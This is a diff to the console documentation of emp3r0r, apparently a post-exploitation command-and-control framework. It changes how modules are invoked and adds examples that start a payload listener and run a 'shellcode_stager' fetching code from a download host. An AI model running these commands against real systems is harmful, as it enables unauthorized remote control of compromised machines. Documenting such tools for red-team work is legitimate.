@@ -15,20 +15,23 @@ The emp3r0r console is a powerful command-line interface based on [Cobra](https:
 | `ls_targets`          | List all connected agents.                                              |
 | `target <id/tag>`     | Select an active agent to interact with.                                |
 | `ls_modules`          | List all available modules.                                             |
-| `use <module>`        | Select a module to use.                                                 |
+| `<module_name>`       | Run a module directly as a root command with flags.                     |
 | `search <keyword>`    | Search for a module by keyword.                                         |
 | `generate`            | Generate a new agent binary. Use flags like `--type`, `--arch`, `--cc`. |
 | `debug --level <0-3>` | Set the debug logging level.                                            |
 
 ## Module Commands
 
-Once a module is selected with `use`:
+Module commands are literal root commands. Use `TAB` to complete module names and flags.
 
-| Command                | Description                                  |
-| :--------------------- | :------------------------------------------- |
-| `info`                 | Show current module options and description. |
-| `set <option> <value>` | Set a value for a module option.             |
-| `run`                  | Execute the current module.                  |
+Examples:
+
+```bash
+listener --payload /tmp/agent --listener http_aes_compressed --port 8080 --compression on --passphrase my_secret_key
+shellcode_stager --DOWNLOAD_HOST 10.0.0.10 --DOWNLOAD_PORT 8080
+```
+
+Use `--help` on any module command to view its flags and descriptions.
 
 ## File System Commands
 
@@ -63,6 +66,6 @@ These commands operate on the **selected agent's** file system.
 
 ## Tips
 
-- **Context Awareness**: The prompt changes to reflect the selected agent and module.
+- **Context Awareness**: The prompt changes to reflect the selected agent and current working directory.
 - **History**: Use Up/Down arrows to navigate command history.
 - **Shortcuts**: Many commands have aliases (e.g., `ls_targets` might have a shorter alias, check `help`).
